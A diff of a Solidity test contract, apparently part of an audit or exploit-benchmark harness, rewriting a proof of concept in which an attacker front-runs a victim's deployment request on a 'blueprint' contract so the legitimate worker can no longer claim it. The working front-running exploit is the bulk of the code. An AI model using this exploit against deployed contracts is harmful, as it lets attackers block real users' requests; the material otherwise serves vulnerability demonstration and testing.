@@ -1,58 +1,60 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
-import "../MockERC721.sol";
 
 contract Exploit_213_L02_r1 is ExhibitHarness {
-    MockERC721 internal nft;
-    address internal victim = address(0xBEEF);
-    address internal worker = address(0xCAFE);
-    address internal attacker = address(0xA77AC);
-
-    function _createRequest(address user, uint256 tokenId, bytes32 pid) internal returns (bytes32) {
-        vm.prank(user);
-        return blueprint.createAgentWithNFT(pid, "proposal", address(0), "server", tokenId);
-    }
+    address constant VICTIM = address(0xBEEF);
+    address constant ATTACKER = address(0xBAD);
+    address constant WORKER = address(0xCAFE);
 
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_front_run", 1);
+        _attacker(ATTACKER);
 
-        _victim(victim);
-        _attacker(attacker);
-        _protocol(address(blueprint));
-        _measureToken(address(mockToken));
+        _setupPayment();
 
-        nft = new MockERC721();
-        blueprint.setNFTContractAddress(address(nft));
-        nft.mint(victim, 1);
-        nft.mint(victim, 2);
+        bytes32 projA = keccak256("projA");
+        bytes32 projB = keccak256("projB");
+        bytes32 reqA = _createRequest(projA);
+        bytes32 reqB = _createRequest(projB);
 
-        // Before: legitimate worker claims a fresh request successfully.
-        bytes32 pidA = keccak256("pidA");
-        bytes32 reqA = _createRequest(victim, 1, pidA);
-        vm.prank(worker);
+        vm.prank(WORKER);
         bool okBefore = _probe(
-            "workerClaimsRequest",
+            "workerAccept",
             address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pidA, reqA)
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", projA, reqA)
         );
-        assertTrue(okBefore, "legitimate worker could not claim fresh request");
+        assertTrue(okBefore, "before probe failed");
 
-        // Attack: victim creates a fresh request, attacker claims it.
-        bytes32 pidB = keccak256("pidB");
-        bytes32 reqB = _createRequest(victim, 2, pidB);
-        vm.prank(attacker);
-        blueprint.submitDeploymentRequest(pidB, reqB);
+        vm.prank(ATTACKER);
+        blueprint.submitDeploymentRequest(projB, reqB);
 
-        // After: legitimate worker can no longer claim the attacked request.
-        vm.prank(worker);
+        vm.prank(WORKER);
         bool okAfter = _probe(
-            "workerClaimsRequest",
+            "workerAccept",
             address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pidB, reqB)
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", projB, reqB)
         );
-        assertFalse(okAfter, "legitimate worker still able to claim attacked request");
+        assertFalse(okAfter, "after probe succeeded");
+    }
+
+    function _setupPayment() private {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
+        mockToken.mint(VICTIM, 1000e18);
+        vm.prank(VICTIM);
+        mockToken.approve(address(blueprint), type(uint256).max);
+    }
+
+    function _createRequest(bytes32 proj) private returns (bytes32) {
+        vm.prank(VICTIM);
+        return blueprint.createAgentWithToken(
+            proj,
+            "base64Proposal",
+            address(0),
+            "serverURL",
+            address(mockToken)
+        );
     }
 }
